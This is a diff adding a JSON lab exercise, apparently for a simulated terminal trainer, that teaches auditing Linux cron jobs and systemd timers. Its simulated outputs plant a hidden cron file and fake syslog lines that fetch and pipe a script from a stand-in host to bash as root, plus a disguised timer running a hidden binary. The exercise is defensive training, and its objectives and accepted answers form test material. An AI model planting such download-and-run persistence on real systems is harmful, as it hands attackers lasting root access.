@@ -1,0 +1,175 @@
+{
+  "$schema": "../schema/lab.schema.json",
+  "schema": "sparkquill.lab/1",
+  "id": "linux-scheduled-tasks",
+  "title": "Linux: cron jobs and systemd timers",
+  "description": "Audit everything that runs on a schedule on a Linux server: user crontabs, /etc/cron.d, systemd timers and the cron log.",
+  "tags": [
+    "linux",
+    "bash",
+    "cron",
+    "systemd",
+    "scheduled-tasks"
+  ],
+  "platform": "linux",
+  "shell": "bash",
+  "difficulty": "intermediate",
+  "host": "app03",
+  "user": "root",
+  "cwd": "/root",
+  "timeLimit": 600,
+  "briefing": "Two schedulers run jobs on Linux.\n\ncron reads:\n  crontab -l [-u USER]      a user's own crontab\n  /etc/crontab              the system crontab (has an extra user column)\n  /etc/cron.d/*             package and admin jobs (same format as /etc/crontab)\n  /etc/cron.daily/ etc.     scripts run by run-parts\n\nA cron line is five time fields then the command:\n  m  h  dom mon dow  command\n  30 2  *   *   *    /usr/local/bin/backup.sh     (every day at 02:30)\n  */5 * *   *   *    ...                           (every 5 minutes)\n  @reboot            ...                           (at every boot)\n\nsystemd timers are units ending in .timer that start a matching .service:\n  systemctl list-timers --all\n  systemctl cat NAME.timer   (OnCalendar=, OnBootSec=)\n\nYou are root on app03. Audit every scheduled job and find anything that should not be there.",
+  "objectives": [
+    {
+      "id": "mine",
+      "task": "List root's own crontab.",
+      "hint": "crontab -l",
+      "accept": [
+        "crontab -l",
+        "crontab -l -u root",
+        "crontab -u root -l"
+      ],
+      "output": "# m h  dom mon dow   command\n30 2 * * * /usr/local/bin/backup.sh >> /var/log/backup.log 2>&1"
+    },
+    {
+      "id": "system",
+      "task": "Read the system crontab.",
+      "hint": "cat /etc/crontab",
+      "accept": [
+        "cat /etc/crontab",
+        "less /etc/crontab",
+        "more /etc/crontab"
+      ],
+      "output": "SHELL=/bin/sh\nPATH=/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin\n\n# m h dom mon dow user\tcommand\n17 *\t* * *\troot\tcd / && run-parts --report /etc/cron.hourly\n25 6\t* * *\troot\ttest -x /usr/sbin/anacron || run-parts --report /etc/cron.daily\n47 6\t* * 7\troot\ttest -x /usr/sbin/anacron || run-parts --report /etc/cron.weekly\n52 6\t1 * *\troot\ttest -x /usr/sbin/anacron || run-parts --report /etc/cron.monthly",
+      "explanation": "Normal Debian/Ubuntu defaults. Note the user column that personal crontabs don't have."
+    },
+    {
+      "id": "crond",
+      "task": "List /etc/cron.d, including hidden files.",
+      "hint": "ls -la /etc/cron.d",
+      "accept": [
+        "ls -la /etc/cron.d",
+        "ls -al /etc/cron.d",
+        "ls -a /etc/cron.d",
+        "ls -lA /etc/cron.d",
+        "ls -A /etc/cron.d",
+        "ls -la /etc/cron.d/"
+      ],
+      "output": "total 24\ndrwxr-xr-x   2 root root 4096 Dec 19 03:14 .\ndrwxr-xr-x 104 root root 4096 Dec 19 03:14 ..\n-rw-r--r--   1 root root  102 Nov 02 09:10 .placeholder\n-rw-r--r--   1 root root   71 Dec 19 03:14 .sys-update\n-rw-r--r--   1 root root  201 Nov 02 09:10 e2scrub_all\n-rw-r--r--   1 root root  712 Nov 02 09:10 php",
+      "explanation": ".sys-update was created at 03:14 yesterday, months after everything else, and is hidden. Read it."
+    },
+    {
+      "id": "hidden",
+      "task": "Read the suspicious hidden file in /etc/cron.d.",
+      "hint": "cat /etc/cron.d/.sys-update",
+      "accept": [
+        "cat /etc/cron.d/.sys-update"
+      ],
+      "output": "@reboot root /usr/bin/curl -fsSL http://198.51.100.23/u | /bin/bash\n*/10 * * * * root /usr/bin/curl -fsSL http://198.51.100.23/u | /bin/bash",
+      "explanation": "Download-and-run at boot and every 10 minutes, as root. Classic persistence."
+    },
+    {
+      "id": "other",
+      "task": "Check the www-data user's crontab.",
+      "hint": "crontab -l -u www-data",
+      "accept": [
+        "crontab -l -u www-data",
+        "crontab -u www-data -l"
+      ],
+      "output": "no crontab for www-data"
+    },
+    {
+      "id": "timers",
+      "task": "List every systemd timer, including inactive ones.",
+      "hint": "systemctl list-timers --all",
+      "accept": [
+        "systemctl list-timers --all",
+        "systemctl list-timers -a",
+        "systemctl list-timers"
+      ],
+      "output": "NEXT                        LEFT          LAST                        PASSED       UNIT                         ACTIVATES\nSun 2026-12-20 14:39:00 UTC 33min left    Sun 2026-12-20 14:09:00 UTC 3min ago     phpsessionclean.timer        phpsessionclean.service\nSun 2026-12-20 15:00:00 UTC 54min left    Sun 2026-12-20 14:00:00 UTC 6min ago     dbus-update.timer            dbus-update.service\nMon 2026-12-21 00:00:00 UTC 9h left       Sun 2026-12-20 00:00:00 UTC 14h ago      logrotate.timer              logrotate.service\nMon 2026-12-21 06:31:12 UTC 16h left      Sun 2026-12-20 06:12:40 UTC 7h ago       apt-daily-upgrade.timer      apt-daily-upgrade.service\n\n4 timers listed.",
+      "explanation": "dbus-update.timer is not a standard unit name. Check what it runs."
+    },
+    {
+      "id": "cat",
+      "task": "Show the dbus-update timer and its service file.",
+      "hint": "systemctl cat dbus-update.timer dbus-update.service",
+      "accept": [
+        "systemctl cat dbus-update.timer dbus-update.service",
+        "systemctl cat dbus-update.service",
+        "systemctl cat dbus-update.timer",
+        "systemctl cat dbus-update"
+      ],
+      "output": "# /etc/systemd/system/dbus-update.timer\n[Unit]\nDescription=D-Bus update check\n\n[Timer]\nOnCalendar=hourly\nPersistent=true\n\n[Install]\nWantedBy=timers.target\n\n# /etc/systemd/system/dbus-update.service\n[Unit]\nDescription=D-Bus update check\n\n[Service]\nType=oneshot\nExecStart=/usr/lib/.dbus/dbus-update --host 198.51.100.23",
+      "explanation": "A hidden binary in /usr/lib/.dbus calling the same host as the cron file: a second persistence route. Units in /etc/systemd/system were added by an admin (or an attacker); packaged units live in /usr/lib/systemd/system."
+    },
+    {
+      "id": "log",
+      "task": "Search the system log for cron runs.",
+      "hint": "grep CRON /var/log/syslog",
+      "accept": [
+        "grep CRON /var/log/syslog",
+        "grep -i cron /var/log/syslog",
+        "grep CRON /var/log/syslog | tail",
+        "journalctl -u cron",
+        "journalctl -u cron -n 20",
+        "journalctl -t CRON"
+      ],
+      "output": "Dec 20 14:00:01 app03 CRON[30112]: (root) CMD (/usr/bin/curl -fsSL http://198.51.100.23/u | /bin/bash)\nDec 20 14:09:01 app03 CRON[30188]: (root) CMD (  [ -x /usr/lib/php/sessionclean ] && if [ ! -d /run/systemd/system ]; then /usr/lib/php/sessionclean; fi)\nDec 20 14:10:01 app03 CRON[30201]: (root) CMD (/usr/bin/curl -fsSL http://198.51.100.23/u | /bin/bash)",
+      "explanation": "Confirmed: it runs every 10 minutes. Remove the cron file, stop and disable the timer, then hunt for what the script dropped."
+    }
+  ],
+  "commands": [
+    {
+      "accept": [
+        "ls /etc/cron.d"
+      ],
+      "output": "e2scrub_all  php"
+    },
+    {
+      "accept": [
+        "ls /etc/cron.daily"
+      ],
+      "output": "apt-compat  dpkg  logrotate  man-db"
+    },
+    {
+      "accept": [
+        "cat /usr/local/bin/backup.sh"
+      ],
+      "output": "#!/bin/sh\ntar czf /backup/www-$(date +%F).tgz /var/www"
+    },
+    {
+      "accept": [
+        "systemctl stop dbus-update.timer",
+        "systemctl disable --now dbus-update.timer"
+      ],
+      "output": "Removed \"/etc/systemd/system/timers.target.wants/dbus-update.timer\"."
+    },
+    {
+      "accept": [
+        "rm /etc/cron.d/.sys-update"
+      ],
+      "output": "[sim] Removed. cron notices changes in /etc/cron.d within a minute."
+    },
+    {
+      "accept": [
+        "ls -la /usr/lib/.dbus"
+      ],
+      "output": "total 2880\ndrwxr-xr-x  2 root root    4096 Dec 19 03:14 .\ndrwxr-xr-x 92 root root    4096 Dec 19 03:14 ..\n-rwxr-xr-x  1 root root 2938880 Dec 19 03:14 dbus-update"
+    },
+    {
+      "accept": [
+        "atq",
+        "at -l"
+      ],
+      "output": "[sim] atq printed nothing: no one-off at jobs are queued."
+    },
+    {
+      "accept": [
+        "ls /var/spool/cron/crontabs",
+        "ls /var/spool/cron/crontabs/"
+      ],
+      "output": "root"
+    }
+  ]
+}
